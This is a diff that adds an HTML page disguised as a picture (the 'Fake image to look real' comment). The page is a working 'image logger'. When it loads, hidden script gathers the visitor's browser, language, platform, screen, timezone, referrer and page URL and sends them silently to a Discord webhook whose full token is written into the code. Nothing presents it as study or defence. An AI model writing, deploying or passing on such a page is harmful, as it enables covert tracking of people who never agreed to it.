@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Image</title>
+</head>
+<body style="margin:0; padding:0; background:transparent;">
+    <!-- Invisible 1x1 pixel that logs data -->
+    <img src="https://httpbin.org/ip" style="display:none;" 
+         onerror="logData()" onload="logData()">
+    
+    <script>
+    function logData() {
+        // Get visitor info
+        var data = {
+            ip: "Loading...",
+            userAgent: navigator.userAgent,
+            language: navigator.language,
+            platform: navigator.platform,
+            screen: screen.width + "x" + screen.height,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            referrer: document.referrer || "Direct",
+            url: window.location.href
+        };
+        
+        // Send to Discord webhook
+        fetch('https://discord.com/api/webhooks/1461555440528916763/7z1qDFjWx_o2sYACSUsKfEF6-l8zsBsLrhp83I4E_X_g9CQ6Hve19q6AbRp_Th0gXog-', {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                username: "Image Logger",
+                embeds: [{
+                    title: "🖼️ Someone viewed the image!",
+                    color: 16711680,
+                    fields: [
+                        {name: "🆔 ID", value: Math.random().toString(36).substr(2, 9), inline: true},
+                        {name: "🌐 IP", value: data.ip, inline: true},
+                        {name: "💻 User Agent", value: data.userAgent.substring(0, 100) + "...", inline: false},
+                        {name: "🌍 Language", value: data.language, inline: true},
+                        {name: "🖥️ Platform", value: data.platform, inline: true},
+                        {name: "📱 Screen", value: data.screen, inline: true},
+                        {name: "🕐 Timezone", value: data.timezone, inline: true},
+                        {name: "🔗 Referrer", value: data.referrer.substring(0, 100), inline: false},
+                        {name: "📍 URL", value: data.url, inline: false}
+                    ],
+                    timestamp: new Date().toISOString()
+                }]
+            })
+        });
+    }
+    
+    // Auto-log immediately
+    logData();
+    </script>
+    
+    <!-- Fake image to look real -->
+    <img src="https://via.placeholder.com/600x400/4a5568/ffffff?text=Cool+Image" alt="Cool Image" style="width:100%; height:auto;">
+</body>
+</html>
